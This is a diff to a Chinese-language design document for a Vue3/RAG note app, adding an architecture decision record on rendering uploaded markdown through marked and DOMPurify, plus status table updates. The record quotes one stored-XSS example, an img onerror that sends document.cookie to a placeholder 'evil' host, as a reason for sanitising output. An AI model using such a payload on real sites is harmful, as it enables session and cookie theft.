@@ -95,9 +95,10 @@ E:\DeepFocus\
 └── web\                              ⭐ 前端 Vue3 + Vite
     └── src\
         ├── api\                      http.js（统一错误格式 + FormData）/ index.js
+        ├── lib\                      ⭐ markdown.js（marked → DOMPurify 清洗）
         ├── views\                    Today / Chat / Plan / Stats / Bank / Docs
-        ├── components\               Icon / Modal
-        └── styles\                   全局样式（13 屏主题化）
+        ├── components\               Icon / Modal / DocReader（资料阅读视图）
+        └── styles\                   app.css（13 屏主题化）/ markdown.css（正文排版）
 ```
 
 ---
@@ -376,6 +377,25 @@ class Settings(BaseSettings):
 
 ---
 
+### ADR-010 资料库：独立阅读视图 + markdown 必须过 DOMPurify
+
+> 2026-11-18。第一版把原文塞进 `<pre>` 弹窗，被当场否掉——表格变成一排 `|`，粗体露出星号。
+
+- **背景**：原文是 markdown（笔记本身、markitdown 转换结果）。第一版用 `<pre>` 原样输出，用户看到的是源码不是文档。改渲染之后还要定两件事：怎么渲染、在哪看。
+- **决策**：
+  1. **渲染**：`marked`（支持 GFM 表格/任务列表/删除线）+ **`DOMPurify` 清洗**，包在 `lib/markdown.js` 的 `renderMarkdown()`
+  2. **位置**：`DocsView` 内部视图切换（列表 ↔ 阅读），正文 `max-width: 46rem`；**不做弹窗**
+- **理由**：
+  - ⭐ **XSS 是硬门槛**：marked 不做任何转义，而原文来自用户上传的文件。有人写 `<img src=x onerror="fetch('http://evil/'+document.cookie)">`，直接 `v-html` 就是存储型 XSS。DOMPurify 剥掉 `<script>` / `on*` 属性 / `javascript:` 链接。**这条不能省，也不能"先显示出来再说"**。
+  - **弹窗不适合长文**：原文平均 6 KB、最大的上万字。840px 宽 × 84vh 高的弹窗里滚动，阅读体验极差；独立视图能给 46rem 行宽和完整排版。
+  - **不引 vue-router**：项目用 `app.page` + `location.hash` 切页，加真路由要动外壳。组件内状态切换够用，代价是 URL 不变、刷新回列表。
+- **代价 / 踩过的坑**：
+  - bundle +85 KB（marked + dompurify）。要优化就动态 `import()`，只在进资料库时加载。
+  - **`display:block` 的 table 不吃 `min-width:100%`**，宽度会塌回内容宽（试过 `max-content + min-width:100%` 也没用）。最终用标准 table 布局 + `width:100%`，宽表格靠单元格内 `break-word` 折行。
+- **状态**：✅ 已实施（2026-11-18）
+
+---
+
 ## 10. 第一阶段**不**做什么
 
 | 不做 | 为什么 |
@@ -401,8 +421,9 @@ class Settings(BaseSettings):
 | 前端 Vue3 + Vite（6 页，接全部接口） | ✅ |
 | 容器化：compose 双容器 + 命名卷 pgdata + 密钥挂载 | ✅ |
 | ⭐ **RAG 入库管道**：多格式 → 切分 → 向量化 → 写两张表 | ✅ 81 篇 / 1428 分块 |
-| ⭐ **资料库接口**：`GET /documents` + `POST /documents` | ✅ 同名覆盖，幂等 |
-| ⭐ **前端资料库页**：真实数据 + 点击/拖拽上传 | ✅ |
+| ⭐ **资料库接口**：`GET` / `POST /documents` | ✅ 同名覆盖，幂等 |
+| ⭐ **文档详情与删除**：`GET` / `DELETE /documents/{id}` | ✅ 两表同事务，无孤儿分块 |
+| ⭐ **资料库前端**：markdown 渲染 + 独立阅读视图 + 搜索 + 行内删除 | ✅ |
 
 ### RAG 关键指标（全部实测，不是估算）
 
